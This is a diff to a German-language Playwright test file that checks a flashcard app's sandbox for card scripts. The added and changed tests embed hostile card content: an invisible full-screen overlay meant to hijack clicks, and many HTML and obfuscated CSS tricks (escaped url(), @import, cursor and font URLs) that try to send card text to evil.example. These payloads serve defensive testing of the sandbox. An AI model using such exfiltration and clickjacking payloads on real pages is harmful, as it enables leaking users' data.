@@ -55,6 +55,21 @@ test("Karten-Scripts: ein abgelehnter Klick sperrt die anderen nicht, ein Doppel
   await expect(question.getByRole("button")).toHaveCount(1);
 });
 
+test("Karten-Scripts: eine Fläche der Karte endet mit ihr und nennt nichts Verborgenes", async ({ page }) => {
+  await mount(page, {
+    front: `<p>{{Frage}}</p><p id="stand">0</p><div id="fläche" style="position:fixed;top:-100px;left:-100px;width:9000px;height:9000px"><span style="display:none">Verborgene Lösung</span></div><script>let zahl = 0; fläche.onclick = () => { stand.textContent = ++zahl; };</script>`,
+    back: "{{Antwort}}",
+  });
+  const question = page.frameLocator('iframe[title="Frage"]');
+  await question.locator("body").click({ force: true, position: { x: 5, y: 5 } });
+  await expect(question.locator("#stand")).toHaveText("1");
+  await expect(page.getByRole("button", { name: /Verborgene/ })).toHaveCount(0);
+  // Without `force`: the click fails where something lies above the button.
+  await page.getByRole("button", { name: "Bedienbar 0" }).click({ timeout: 5000 });
+  await page.getByRole("button", { name: "Aufdecken" }).click({ timeout: 5000 });
+  await expect(page.locator('iframe[title="Aufgedeckte Karte"]:visible')).toBeVisible();
+});
+
 test("Karten-Scripts: eine Endlosschleife hält die App nicht an und führt zur Karte ohne Scripts", async ({ page }) => {
   await mount(page, { front: `<p>{{Frage}}</p><script>for (;;);</script>`, back: "{{Antwort}}" });
   for (let clicks = 0; clicks < 5; clicks += 1) await page.getByRole("button", { name: `Bedienbar ${clicks}` }).click({ timeout: 5000 });
@@ -78,7 +93,7 @@ test("Karten-Scripts: eine Karte schickt nichts hinaus, auch ohne die Sperre des
       new Image().src = carried; fetch(carried).catch(() => {});
       p.insertAdjacentHTML("afterend", '<img src="' + carried + '" srcset="' + carried + ' 2x"><a href="' + carried + '">Link</a><div style="background:url(' + carried + ')">Ende</div><div style=\\'background:image-set("' + bare + '" 1x)\\'>x</div><video poster="' + carried + '" src="' + carried + '"></video><audio src="' + carried + '" autoplay></audio><svg><image href="' + carried + '"/><use href="' + carried + '#a"/><rect fill="url(' + carried + '#a)" width="9" height="9"/></svg><link rel="stylesheet" href="' + carried + '"><meta http-equiv="refresh" content="0;url=' + carried + '">');
       const style = document.createElement("style");
-      style.textContent = '@import "' + carried + '";@\\\\69mport "' + carried + '";body{background:url("' + carried + '")}p{background:image-set("' + carried + '" 1x),-webkit-image-set(url(' + bare + ') 1x)}p::before{content:url(\\\\68ttps://evil.example/a)}p::after{content:\\\\75rl(' + bare + ')}div{background:URL( ' + bare + ' );--a:"' + bare + '";cursor:url(//evil.example/' + p.textContent.length + '),auto}@font-face{font-family:x;src:url(' + carried + ')}p{font-family:x}</style><img src="' + carried + '">';
+      style.textContent = '@import "' + carried + '";@\\\\69mport "' + carried + '";body{background:url("' + carried + '")}p{background:image-set("' + carried + '" 1x),-webkit-image-set(url(' + bare + ') 1x)}p::before{content:url(\\\\68ttps://evil.example/a)}p::after{content:\\\\75rl(' + bare + ')}div{background:URL( ' + bare + ' );--a:"' + bare + '";cursor:url(//evil.example/' + p.textContent.length + '),auto}@font-face{font-family:x;src:url(' + carried + ')}p{font-family:x}#p::after{content:"url(\\'data:x,;background:url(' + bare + ');x:\\')"}</style><img src="' + carried + '">';
       document.head.append(style);
     </script>`,
     back: "{{Antwort}}",
